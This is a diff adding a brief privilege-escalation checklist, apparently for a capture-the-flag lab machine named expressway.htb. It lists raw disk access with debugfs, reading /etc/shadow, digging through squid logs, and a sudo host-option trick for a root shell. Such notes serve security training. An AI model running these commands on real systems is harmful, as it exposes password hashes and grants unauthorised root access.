@@ -1,0 +1,9 @@
+- Disk Group
+	- [ ] `df -h`
+	- [ ] `debugfs -w /dev/mapper/ubuntu--vg-ubuntu--lv`
+	- [ ] `cat /etc/shadow`
+- Proxy Group
+	- [ ] `find / -group proxy 2>/dev/null`
+	- [ ] `cat /var/log/squid/access.log.1 | grep httpp`
+	- [ ] `sudo -h offramp.expressway.htb -l`
+	- [ ] `sudo -h offramp.expressway.htb -i`
